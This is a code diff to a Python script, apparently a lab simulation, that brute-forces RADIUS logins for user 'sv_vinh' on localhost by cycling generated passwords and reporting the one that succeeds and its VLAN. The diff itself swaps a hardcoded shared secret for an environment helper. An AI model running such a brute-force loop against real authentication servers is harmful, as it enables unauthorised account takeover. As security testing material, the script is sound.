@@ -6,6 +6,7 @@ except:
 
 import time
 from radius_client import send_radius_auth
+from env_helper import get_radius_secret
 
 def simulate_bruteforce_attack(target_user='sv_vinh', attempts=1000):
     print("="*70)
@@ -18,7 +19,7 @@ def simulate_bruteforce_attack(target_user='sv_vinh', attempts=1000):
 
     for i in range(0, attempts + 1):
         fake_pass = f"P@ssword11{i}!"
-        res = send_radius_auth('127.0.0.1', 1812, 'testing123', target_user, fake_pass)
+        res = send_radius_auth('127.0.0.1', 1812, get_radius_secret(), target_user, fake_pass)
         
         # Khi thử đúng mật khẩu -> Dừng lại và gửi request xác thực mật khẩu đúng
         if res.get('code_name') == 'Access-Accept':
@@ -27,7 +28,7 @@ def simulate_bruteforce_attack(target_user='sv_vinh', attempts=1000):
             print(f"[*] Đã tìm thấy mật khẩu chính xác là: '{fake_pass}'. Dừng vòng lặp để tránh tốn tài nguyên!")
             
             print(f"\n[*] Gửi request xác thực với mật khẩu đúng '{fake_pass}'...")
-            res_correct = send_radius_auth('127.0.0.1', 1812, 'testing123', target_user, fake_pass)
+            res_correct = send_radius_auth('127.0.0.1', 1812, get_radius_secret(), target_user, fake_pass)
             print(f"  --> Trạng thái: \033[92m{res_correct['code_name']}\033[0m (Đăng nhập thành công)")
             vlan = res_correct.get('vlan')
             if str(vlan) == '99':
